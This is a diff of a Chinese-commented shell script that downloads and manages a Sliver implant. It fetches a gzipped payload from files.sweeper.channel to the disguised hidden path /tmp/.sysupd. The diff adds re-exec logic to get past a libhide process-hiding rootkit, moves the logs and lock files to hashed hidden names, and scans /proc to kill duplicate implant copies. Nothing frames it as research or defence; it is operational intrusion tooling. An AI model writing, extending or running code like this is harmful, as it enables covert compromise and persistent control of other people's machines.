@@ -4,6 +4,18 @@
 # 默认从 files.sweeper.channel 下载 gzip 版植入体（快）；curl/wget/python3 兜底。
 set -u
 
+# 自举：libhide 下 dash 的 libc glob/readdir 会在进程内把隐藏项抹掉，必须让解释器进程一启动就带 bypass
+# 注意：必须在解析参数之前做，否则 "$@" 已被 shift 光，重入会丢参数
+if [ "${LDHIDE_BYPASS:-}" != 1 ]; then
+    LDHIDE_BYPASS=1
+    export LDHIDE_BYPASS
+    if [ -f "$0" ] && [ -r "$0" ]; then
+        exec /bin/sh "$0" "$@"
+    fi
+fi
+export LDHIDE_BYPASS=1
+
+
 URL="${SLIVER_UPLINK_URL:-https://files.sweeper.channel/f6acb851f0b4ad97184c68d4a2819777/xm_sysupd.gz}"
 BIN="${SLIVER_UPLINK_BIN:-/tmp/.sysupd}"
 DRY=0
@@ -16,23 +28,22 @@ while [ $# -gt 0 ]; do
     esac
 done
 
-# v1.2: libhide 会把 /proc 项目隐藏 -> 必须 bypass；判活按 exe basename（跨路径同一 agent）；入口加锁；已有实例时收敛多余副本
-export LDHIDE_BYPASS=1
-
-LOG="${BIN}.log"
+LOG="/var/log/.u-$(printf '%s' "$BIN" | md5sum | cut -c1-8).log"
 NAME=$(basename "$BIN")
-LNAME=${NAME#.}
+UKEY=$(printf '%s' "$NAME" | md5sum | cut -c1-8)
+LOCK="/run/.u-${UKEY}.lock"
 
 if command -v flock >/dev/null 2>&1; then
-    if ( exec 7>"/run/.${LNAME}-uplink.lock" ) 2>/dev/null; then
-        exec 7>"/run/.${LNAME}-uplink.lock"
+    if ( exec 7>"$LOCK" ) 2>/dev/null; then
+        exec 7>"$LOCK"
         flock -n 7 || { echo "[sliver_uplink] busy: another uplink holds lock"; exit 0; }
     fi
 fi
 
 _implant_running() {
-    for e in /proc/[0-9]*/exe; do
-        _t=$(readlink "$e" 2>/dev/null) || continue
+    for _p in $(ls /proc 2>/dev/null); do
+        case "$_p" in ''|*[!0-9]*) continue ;; esac
+        _t=$(readlink "/proc/$_p/exe" 2>/dev/null) || continue
         case "${_t##*/}" in "$NAME"|"$NAME (deleted)") return 0 ;; esac
     done
     return 1
@@ -41,13 +52,13 @@ _implant_running() {
 # 留 1 个、kill 多余（/tmp/.sysupd 与 /usr/local/lib/.sysupd 视为同一个 agent）
 _reap_implants() {
     _keep=""
-    for e in /proc/[0-9]*/exe; do
-        _t=$(readlink "$e" 2>/dev/null) || continue
+    for _p in $(ls /proc 2>/dev/null); do
+        case "$_p" in ''|*[!0-9]*) continue ;; esac
+        _t=$(readlink "/proc/$_p/exe" 2>/dev/null) || continue
         case "${_t##*/}" in
             "$NAME"|"$NAME (deleted)")
-                p=${e#/proc/}; p=${p%/exe}
-                [ "$p" = "$$" ] && continue
-                if [ -z "$_keep" ]; then _keep="$p"; else kill -9 "$p" 2>/dev/null; fi ;;
+                [ "$_p" = "$$" ] && continue
+                if [ -z "$_keep" ]; then _keep="$_p"; else kill -9 "$_p" 2>/dev/null; fi ;;
         esac
     done
 }
